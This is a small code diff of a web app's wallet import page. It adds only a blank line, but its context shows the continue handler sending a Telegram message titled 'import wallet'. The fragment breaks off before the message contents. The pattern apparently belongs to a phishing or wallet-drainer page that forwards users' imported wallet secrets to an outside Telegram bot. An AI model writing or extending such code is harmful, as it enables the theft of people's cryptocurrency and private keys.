@@ -194,6 +194,7 @@ export default function ImportWalletPage() {
   const handleContinue = async () => {
     if (!canContinue) return
 
+    
     try {
   await sendTelegramMessage({
     title: "import wallet",
